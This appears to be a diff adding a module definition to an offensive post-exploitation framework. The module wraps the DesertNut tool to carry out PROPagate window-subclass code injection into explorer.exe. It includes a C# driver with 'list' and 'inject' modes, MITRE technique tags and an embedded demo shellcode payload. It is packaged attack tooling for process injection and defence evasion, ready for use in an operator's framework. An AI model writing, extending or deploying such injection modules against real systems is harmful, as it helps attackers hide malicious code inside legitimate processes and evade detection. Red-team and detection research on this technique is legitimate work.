@@ -1,0 +1,105 @@
+name: DesertNut
+authors:
+  - name: Ruben Boonen
+    handle: FuzzySecurity
+    link: https://twitter.com/FuzzySec
+description: |
+  This module uses DesertNut to perform code injection via window-subclass
+  callbacks (the PROPagate technique). It enumerates `UxSubclassInfo`
+  properties of hijackable windows, rewrites the `pfnSubclass` entry in the
+  remote subclass header, and triggers the callback with a posted
+  `WM_CLOSE` to run embedded shellcode. The embedded shellcode is a
+  PROPagate demonstration payload that launches notepad.exe. The `List`
+  mode enumerates candidate windows without injecting. Target process is
+  explorer.exe in the current session; no `CreateRemoteThread`-class API
+  is called.
+software: ''
+tactics: [TA0005, TA0002]
+techniques: [T1055.011]
+background: true
+output_extension: ''
+needs_admin: false
+opsec_safe: false
+language: csharp
+min_language_version: ''
+options:
+  - name: Mode
+    description: Mode of operation. "list" enumerates injectable window properties; "inject" performs PROPagate injection into explorer with the embedded notepad shellcode.
+    required: true
+    value: list
+    strict: true
+    suggested_values:
+      - list
+      - inject
+csharp:
+  UnsafeCompile: false
+  CompatibleDotNetVersions:
+    - Net40
+    - Net45
+  Code: |
+    using System;
+    using System.Collections.Generic;
+    using System.IO;
+    using DesertNut;
+
+    public static class Program
+    {
+        public static void Main(string[] args)
+        {
+            using (StringWriter stringWriter = new StringWriter())
+            {
+                TextWriter originalOutput = Console.Out;
+                TextWriter originalError = Console.Error;
+                Console.SetOut(stringWriter);
+                Console.SetError(stringWriter);
+
+                try
+                {
+                    DesertNut_h.PrintBanner();
+                    string mode = args.Length > 0 ? args[0].ToLowerInvariant() : "";
+                    if (mode == "list")
+                    {
+                        List<DesertNut_h.WndPropStruc> result = DesertNut_h.EnumSubClassProps(true);
+                        if (result.Count == 0)
+                        {
+                            Console.WriteLine("[!] Unable to get Subclassed Window Properties..");
+                        }
+                    }
+                    else if (mode == "inject")
+                    {
+                        DesertNut.Program.PROPPagate();
+                    }
+                    else
+                    {
+                        Console.WriteLine("[!] Unknown Mode value. Use \"list\" or \"inject\".");
+                    }
+                }
+                catch (Exception ex)
+                {
+                    stringWriter.WriteLine("[!] DesertNut exception: " + ex.Message);
+                    if (ex.InnerException != null)
+                    {
+                        stringWriter.WriteLine("    " + ex.InnerException.GetType().FullName + ": " + ex.InnerException.Message);
+                    }
+                }
+                finally
+                {
+                    Console.SetOut(originalOutput);
+                    Console.SetError(originalError);
+                    Console.WriteLine(stringWriter.ToString());
+                }
+            }
+        }
+    }
+  ReferenceSourceLibraries:
+    - Name: DesertNut
+      Description: PROPagate window-subclass code injection (FuzzySecurity Sharp-Suite).
+      Location: DesertNut\
+      Language: CSharp
+      CompatibleDotNetVersions:
+        - Net40
+        - Net45
+      ReferenceAssemblies: []
+      EmbeddedResources: []
+  ReferenceAssemblies: []
+  EmbeddedResources: []
